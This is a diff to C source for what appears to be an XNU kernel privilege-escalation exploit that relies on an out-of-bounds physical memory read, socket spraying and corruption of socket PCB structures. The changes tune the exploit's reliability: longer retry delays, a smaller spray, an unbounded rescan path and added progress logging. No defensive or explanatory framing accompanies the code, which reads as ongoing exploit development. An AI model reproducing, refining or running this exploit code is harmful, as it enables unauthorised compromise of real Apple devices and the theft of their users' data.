@@ -81,7 +81,7 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 
 #define PE_V2_MAX_RETRIES              15
 #define PE_V2_RETRY_SETTLE_SECONDS     2
-#define PE_V2_BOUNDED_SEARCH           1
+#define PE_V2_BOUNDED_SEARCH           0
 
 #define PE_V2_RACE_INNER_CAP           80
 #define PE_V2_RACE_INNER_BONUS         30
@@ -762,7 +762,7 @@ static kern_return_t physical_oob_read_mo_with_retry(
     for (unsigned attempt = 0; attempt < PHYSICAL_OOB_READ_RETRY_LIMIT; attempt++) {
         kr = physical_oob_read_mo(memoryObject, memoryObjectOffset, size, offset, buffer);
         if (kr == KERN_SUCCESS) return KERN_SUCCESS;
-        usleep(100);
+        usleep(2000);
     }
     printf("[-] physical_oob_read_mo_with_retry: giving up offset=%#llx\n",
            memoryObjectOffset);
@@ -1307,7 +1307,7 @@ static bool pe_v2(void) {
 
                 uint64_t socketsBeforePage = fastSocketPortsCount;
                 for (uint64_t sc = 0;
-                     sc < (maxSocketsCount / splitCount) * 2 &&
+                     sc < (maxSocketsCount / splitCount) &&
                      fastSocketPortsCount < maxSocketsCount;
                      sc++) {
                     mach_port_t port = spray_socket_fast();
@@ -1322,6 +1322,8 @@ static bool pe_v2(void) {
                     sleep(1);
                     break;
                 }
+
+                usleep(50000);
 
                 if (find_and_corrupt_socket(memoryObject, seekingOffset,
                                              readBuffer, writeBuffer, nil,
@@ -1346,13 +1348,16 @@ static bool pe_v2(void) {
                         break;
                     }
                     seekingOffset = 0;
+                    printf("[i] pe_v2: rescan from 0 with %llu sockets active\n",
+                           fastSocketPortsCount);
                 }
             }
 #if !PE_V2_BOUNDED_SEARCH
-            else if (find_and_corrupt_socket(memoryObject, seekingOffset,
+            else if (fastSocketPortsCount > 0 &&
+                     find_and_corrupt_socket(memoryObject, seekingOffset,
                                                 readBuffer, writeBuffer, nil,
                                                 false) == KERN_SUCCESS) {
-                printf("[+] pe_v2: offset %#llx: Found PCB page!\n", seekingOffset);
+                printf("[+] pe_v2: offset %#llx: Found PCB via rescan!\n", seekingOffset);
                 success = true;
                 break;
             }
